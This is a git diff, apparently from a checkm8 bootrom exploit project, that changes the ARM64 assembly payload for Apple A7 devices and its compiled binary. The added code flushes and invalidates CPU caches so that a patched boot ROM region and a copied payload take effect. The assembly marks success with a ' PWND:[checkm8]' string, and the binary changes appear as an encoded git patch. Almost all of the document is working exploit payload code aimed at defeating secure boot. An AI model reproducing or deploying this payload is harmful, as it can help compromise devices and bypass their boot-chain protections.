@@ -1,0 +1,49 @@
+diff --git a/payload_A7.S b/payload_A7.S
+index 74efb59..c3ab859 100644
+--- a/payload_A7.S
++++ b/payload_A7.S
+@@ -78,8 +78,30 @@ _find_zero_loop:
+ 	str w0, [x3], #4
+ 	str w0, [x3]
+ 
++	// Flush D-cache to PoU and invalidate I-cache for patched VROM and copied payload
++	mov x3, #0x5480
++	movk x3, #1, lsl #32
++	dc cvau, x3
++	add x3, x3, #0x40
++	dc cvau, x3
++	ldr x1, =patch_addr
++	dc cvau, x1
++	ldr x0, =payload_dest
++	ldr x2, =payload_sz
++	add x2, x0, x2
++_flush_payload:
++	dc cvau, x0
++	add x0, x0, #0x40
++	cmp x0, x2
++	b.lo _flush_payload
++	dsb sy
++	ic iallu
++	dsb sy
++	isb
++
+ 	ldp x29, x30, [sp], #0x10
+ 	ret
+ 
++.align 3
+ PWND_STR:
+ .asciz " PWND:[checkm8]"
+diff --git a/payload_A7.bin b/payload_A7.bin
+index d21d0f794c4d157778b3df8a06070480a36f8779..5051508fe0163255c639644e424f721ff3019990 100644
+GIT binary patch
+delta 211
+zcmZ3$^n$7WZ}t9_3pf}e4skF<#4|Ab1ksEJ3=<t07=9}L|1Z$Q!4RRyz|;+*7jrN~
+zBrw=t1F2_VVVKCs;9z<1|9?|OHU<GD9*31oJPa!jurowFWM_y_V6eXip&2Y00(J!*
+z1dB23Ojxih=mB#}5o5rrAVrpjiS?Eq%oDmUDKi}Sq+HE?HJO2NB8Xnd!VsZY&3#pY
+xi6MfCnIVFSfvH=en)@mP1LH(_2Bz1G|Njq}Z_j*HzLeuCh`w*ne0AcE3;-x8L$v?^
+
+delta 138
+zcmaFCw1BDpZ}t9_32Y1zO>7Ji@eB+<K{TTQ!$e00hM$W6{|h*=F+?abFm;3IWHyF~
+z1P1$SAoUC^3=<g{94rt1|8M$`nL$8_$6+NC55vj^R)&a$tPBwf4EEO`G=n8Wz^<T1
+euo%P6gax~T9x%5QF$Sy(Qe<hESZ_IrF#`bmCnzZZ
+
